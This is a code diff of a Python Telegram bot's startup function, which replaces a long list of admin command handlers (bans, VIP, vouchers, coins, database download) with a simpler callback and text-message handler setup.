-    application.add_handler(CommandHandler("revoke", revoke_vip_cmd))
-    application.add_handler(CommandHandler("ban", ban_cmd))
-    application.add_handler(CommandHandler("unban", unban_cmd))
-    application.add_handler(CommandHandler("addchannel", add_channel_cmd))
-    application.add_handler(CommandHandler("remchannel", remove_channel_cmd))
-    application.add_handler(CommandHandler("logs", logs_cmd))
-    application.add_handler(CommandHandler("genvoucher", gen_voucher_cmd))
-    application.add_handler(CommandHandler("delvoucher", del_voucher_cmd))
-    application.add_handler(CommandHandler("givecoins", give_coins_cmd))
-    application.add_handler(CommandHandler("maint", maint_cmd))
-    application.add_handler(CommandHandler("downloaddb", download_db_cmd))
-    application.add_handler(CommandHandler("setprice", setprice_cmd))
-    application.add_handler(CommandHandler("setpowers", setpowers_cmd))
+    app.add_handler(CallbackQueryHandler(handle_callback))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_message))
 
-    # ---- Callback query handler ----
-    application.add_handler(CallbackQueryHandler(handle_callback))
-
-    # ---- Document handler for apis.txt upload ----
-    application.add_handler(MessageHandler(filters.Document.ALL, handle_api_document))
-
-    # ---- Text handler (last) — reply keyboard + state machine ----
-    application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text))
-
-    logger.info("🚀 Starting Stallion Premium Bot…")
-    application.run_polling(allowed_updates=Update.ALL_TYPES, drop_pending_updates=True)
+    logger.info("Bot is running...")
+    app.run_polling(drop_pending_updates=True)
 
 
 if __name__ == "__main__":
